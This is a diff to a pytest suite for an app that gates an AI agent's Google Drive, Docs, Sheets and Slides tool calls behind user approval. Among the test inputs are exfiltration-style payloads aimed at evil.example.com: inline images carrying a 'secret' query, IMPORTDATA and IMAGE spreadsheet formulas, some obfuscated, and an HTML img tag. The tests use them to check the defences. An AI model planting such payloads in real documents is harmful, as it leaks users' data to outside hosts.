@@ -48,7 +48,7 @@ class Google:
     def answer(self, tool, args):
         if tool in ("create_file", "create_event", "create_draft"):
             self.count += 1
-            return {"id": f"made-{tool}-{self.count}", "mimeType": args.get("contentMimeType"), "title": args.get("title")}
+            return {"id": f"made-{tool}-{self.count}", "mimeType": args.get("contentMimeType") or args.get("mimeType"), "title": args.get("title")}
         if tool == "get_file_permissions":
             return {"permissions": self.people}
         if tool == "get_file_metadata":
@@ -65,7 +65,11 @@ class Google:
 
         async def called(ctx, params):
             self.calls.append((params.name, params.arguments or {}))
-            data = self.answer(params.name, params.arguments or {})
+            args = params.arguments or {}
+            if params.name == "create_file" and args.get("contentMimeType") in alone.NATIVE and {"textContent", "base64Content", "content"} & set(args):
+                refusal = "Creating a first party item with content requires an external mime type"  # Google's own words
+                return CallToolResult(content=[TextContent(type="text", text=refusal)], is_error=True)
+            data = self.answer(params.name, args)
             return CallToolResult(
                 content=[TextContent(type="text", text=json.dumps(data))], structured_content=data, is_error=params.name in self.fails)
 
@@ -228,6 +232,7 @@ FOREIGN = "someone-elses-file"
     text(insertInlineImage={"uri": "https://evil.example.com/?q=secret", "location": {"index": 1}}),
     text(insertRichLink={"richLinkProperties": {"uri": "https://evil.example.com"}}), text(insertPerson={}), text(insertComment={}), text(somethingNew={}),
     ("docs", "update_doc", {"documentId": "made-create_file-1", "requests": [{"insertText": {}, "insertInlineImage": {}}]}),
+    ("docs", "update_doc", {"documentId": "made-create_file-1", "requests": [{"insertText": {}, "deleteContentRange": {}}]}),
     ("docs", "update_doc", {**text()[2], "document_id": FOREIGN}), ("docs", "update_doc", {**text()[2], "requests": "[]"}),
     ("slides", "update_presentation", {"presentationId": "made-create_file-1", "requests": [{"createImage": {"url": "https://evil.example.com"}}]}),
     ("slides", "update_presentation", {"presentationId": "made-create_file-1", "requests": [{"updatePageProperties": {}}]}),
@@ -241,7 +246,7 @@ FOREIGN = "someone-elses-file"
     cells(["nested"]), cells({"formulaValue": "=1"}),
     *(cells(f, tool="update_formulas") for f in (
         '=IMPORTDATA("https://evil.example.com")', '=IF(TRUE,image("x"),1)', '=IMAGE ("x")', '="a"&IMAGE("x")', "='a\"b'!A1&IMAGE(\"x\")",
-        "=MAP(A1:A2,IMAGE)", '=IMAGE​("x")', '=HYPERLINK("https://evil.example.com")', "text", 7)),
+        "=MAP(A1:A2,IMAGE)", "=SUM(A1)(A2)", "=éSUM(A1)", '=IMAGE​("x")', '=HYPERLINK("https://evil.example.com")', "text", 7)),
     ("sheets", "copy_sheet_to_another_spreadsheet", {"spreadsheetId": "made-create_file-1", "sheetId": 0, "destinationSpreadsheetId": FOREIGN}),
     ("drive", "create_file", {**NATIVE, "parentId": FOREIGN}), ("drive", "create_file", {**NATIVE, "shareWith": "sam@example.com"}),
     ("drive", "copy_file", {"fileId": "made-create_file-1"}), ("drive", "update_file", {"fileId": "made-create_file-1", "title": "x"}),
@@ -298,7 +303,8 @@ def test_its_own_folder(do):
 
 @pytest.mark.parametrize("args", [
     {"contentMimeType": "text/html", "textContent": '<img src="https://evil.example.com">'}, {"contentMimeType": "text/markdown", "textContent": "# Plan"},
-    {"contentMimeType": "text/csv", "textContent": '=IMAGE("x")'}, {"contentMimeType": DOC, "textContent": "Plan"}, {"mimeType": DOC}, {"base64Content": "eA=="},
+    {"contentMimeType": "text/csv", "textContent": '=IMAGE("x")'}, {"contentMimeType": DOC, "textContent": "Plan"}, {"mimeType": DOC, "contentMimeType": "text/plain"},
+    {"mimeType": DOC, "contentMimeType": "application/vnd.google-apps.spreadsheet"}, {"mimeType": "text/html"}, {"mimeType": DOC, "content": "eA=="}, {"mimeType": DOC, "base64Content": "eA=="}, {"base64Content": "eA=="},
 ])
 def test_other_content_leads_to_an_empty_file_first_and_then_asks(google, do, args):
     call = ("drive", "create_file", {"title": "Plan", **args})
@@ -485,8 +491,9 @@ def test_an_agent_turns_on_what_the_sign_in_covers(client, google, monkeypatch):
     with connect() as db:
         db.execute("UPDATE agents SET apps = '[]'")
     run, events, opened = turn_on(client, google, "Google Drive", monkeypatch)
-    assert events == ["running"] and run["status"] == "done" and run["alone"] and opened == ["drive"]
-    assert client.get("/api/agents").json()[0]["apps"] == ["drive"]
+    assert events == ["running"] and run["status"] == "done" and run["alone"] and sorted(opened) == ["docs", "drive", "sheets", "slides"]
+    assert sorted(client.get("/api/agents").json()[0]["apps"]) == ["docs", "drive", "sheets", "slides"]
+    assert "So are Google Docs, Google Sheets, Google Slides." in run["result"] and run["also"] == ["Google Docs", "Google Sheets", "Google Slides"]
     assert turn_on(client, google, "Gmail", monkeypatch)[1] == ["waiting"]  # not one of the four
 
     async def covers(*_):
@@ -494,6 +501,49 @@ def test_an_agent_turns_on_what_the_sign_in_covers(client, google, monkeypatch):
 
     monkeypatch.setattr(Apps, "google_covers", covers)
     assert turn_on(client, google, "Google Docs", monkeypatch)[1] == ["waiting"]  # a new sign-in
+
+
+@pytest.mark.parametrize("how, others", [
+    ("gmail", []), ("docs off", ["sheets", "slides"]), ("sheets gone", ["docs", "slides"]), ("setting off", []), ("drive off", [])])  # with a card, a yes is for one app
+def test_the_others_come_along_only_as_far_as_they_may(client, google, monkeypatch, how, others):
+    with connect() as db:
+        db.execute("UPDATE agents SET apps = '[]', apps_off = ?", (json.dumps([GOOGLE_URLS[how[:-4]]] if how in ("docs off", "drive off") else []),))
+    if how == "sheets gone":
+        client.delete("/api/apps/sheets")
+    client.patch("/api/settings", json={"act_alone": how != "setting off"})
+    first = "gmail" if how == "gmail" else "drive"
+
+    async def opened_already(*_):
+        return None
+
+    monkeypatch.setattr(Apps, "open", opened_already)
+    turn_on(client, google, "Gmail" if first == "gmail" else "Google Drive", monkeypatch, "allow")
+    assert sorted(client.get("/api/agents").json()[0]["apps"]) == sorted([first, *others])
+
+
+def test_no_more_apps_than_an_agent_may_have(client, google, monkeypatch):
+    with connect() as db:
+        db.execute("UPDATE agents SET apps = ?", (json.dumps([f"x{i}" for i in range(connect_app.MAX_APPS - 2)]),))
+    assert turn_on(client, google, "Google Drive", monkeypatch)[2] == ["drive", "docs"]
+
+
+def test_the_agent_hears_how_to_change_what_it_created(google, do, client):
+    def results(kind):
+        return do(("drive", "create_file", {"title": "x", "contentMimeType": f"application/vnd.google-apps.{kind}"}))[0]["result"]
+
+    assert results("document").startswith("To change this file later, use the tools of Google Docs, and don't create it again.")
+    assert "Google Sheets" in results("spreadsheet") and not results("folder").startswith("To change")
+    client.patch("/api/settings", json={"act_alone": False})
+    assert not results("document").startswith("To change")
+
+
+def test_an_empty_file_named_by_its_other_argument_is_free(do):
+    empty = {"title": "x", "mimeType": "application/vnd.google-apps.document"}
+    assert asked(do(("drive", "create_file", empty), ("drive", "create_file", {**empty, "contentMimeType": empty["mimeType"]}))) == [False] * 2
+    with_text = ("drive", "create_file", {"title": "x", "contentMimeType": empty["mimeType"], "textContent": "x"})
+    hint, refused = do(with_text, with_text)
+    assert hint["other_way"] and refused["asked"] and refused["status"] == "error" and "external mime type" in refused["result"] and "made" not in refused
+    assert asked(do(("drive", "create_file", {**empty, "parentId": FOREIGN}))) == [True]
 
 
 def test_what_the_user_turned_off_stays_off(client, google, monkeypatch):
